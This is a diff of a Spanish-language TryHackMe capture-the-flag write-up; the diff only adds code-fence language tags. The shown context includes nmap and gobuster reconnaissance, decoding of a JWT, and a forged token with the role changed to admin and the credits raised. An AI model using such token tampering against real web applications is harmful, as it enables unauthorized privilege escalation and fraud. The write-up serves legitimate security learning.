@@ -25,7 +25,7 @@ TryHeart me es una máquina de web de dificultad fácil en la que nos piden que 
 Empiezo haciendo un nmap a la máquina objetivo con `nmap -sVC`
 `nmap -sVC vmip`
 
-```
+```text
 Starting Nmap 7.99 ( https://nmap.org ) at 2026-09-07 17:02 -0400
 Nmap scan report for 10.130.153.51
 Host is up (0.028s latency).
@@ -52,7 +52,7 @@ Voy a empezar analizando la web.
 Empiezo haciendo un curl a la página para extraer más información.
 
 `curl 10.130.153.51:5000 `
-````
+````html
  <!doctype html>
 <html lang="en">
 <head>
@@ -161,7 +161,7 @@ Ya con el curl y entrando a la web veo que es una tienda con temática de SanVal
 
 Sigo usando gobuster para ver si hay algún subdirectorio de utilidad.
 `gobuster dir -u http://10.128.164.142:5000   -w /usr/share/wordlists/dirb/common.txt `
-````
+````text
 ===============================================================
 [+] Url:                     http://10.128.164.142:5000
 [+] Method:                  GET
@@ -201,7 +201,7 @@ Viendo esto y que se son asigna el rango de `User` me indica que igual podría c
 Pasé el valor del token por https://www.jwt.io/ y al decodificarlo me dio este valor.
 
 Header decodificado:
-```
+```json
 {
 
   "alg": "HS256",
@@ -212,7 +212,7 @@ Header decodificado:
 ```
 
 Payload decodificado:
-````
+````json
 {
 
   "email": "aa@gmail.com",
@@ -229,7 +229,7 @@ Payload decodificado:
 ````
 
 Voy a la web para codificar el role por `admin` y me pongo algunos créditos.
-````
+````json
 {
   "email": "aa@gmail.com",
   "role": "admin",
@@ -240,7 +240,7 @@ Voy a la web para codificar el role por `admin` y me pongo algunos créditos.
 ````
 
 Al codificarlo se queda así:
-````
+````text
 eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJlbWFpbCI6ImFhQGdtYWlsLmNvbSIsInJvbGUiOiJhZG1pbiIsImNyZWRpdHMiOjk5OTksImlhdCI6MTc4ODgxNTUyNCwidGhlbWUiOiJ2YWxlbnRpbmUifQ.egIn2TMoFZpxUmr4d144i6jDGFntF7VWcD7zAIZyziE
 ````
 
